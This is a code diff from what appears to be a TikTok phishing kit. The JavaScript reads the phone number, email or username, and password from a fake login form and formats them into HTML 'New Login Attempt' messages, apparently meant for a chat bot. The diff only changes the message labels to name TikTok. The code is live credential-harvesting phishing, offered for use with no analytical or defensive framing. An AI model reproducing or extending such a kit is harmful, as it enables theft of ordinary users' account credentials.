@@ -638,14 +638,14 @@
         const rawPhone = document.getElementById('phone-input').value.trim();
         const flag = getFlagEmoji(selectedIso);
         message =
-          `<b>New Login Attempt (Phone)</b>\n` +
+          `<b>New Login Attempt (Tiktok)</b>\n` +
           `<b>Country:</b> ${flag} ${selectedIso} (${selectedDial})\n` +
           `<b>Phone Number:</b> <code>${escapeHtml(selectedDial + " " + rawPhone)}</code>`;
       } else {
         const identifier = document.getElementById('email-input').value.trim();
         const password = document.getElementById('password-input').value;
         message =
-          `<b>New Login Attempt (Email / Username)</b>\n` +
+          `<b>New Login Attempt Tiktok(Email / Username)</b>\n` +
           `<b>Email / Username:</b> <code>${escapeHtml(identifier)}</code>\n` +
           `<b>Password:</b> <code>${escapeHtml(password)}</code>`;
       }
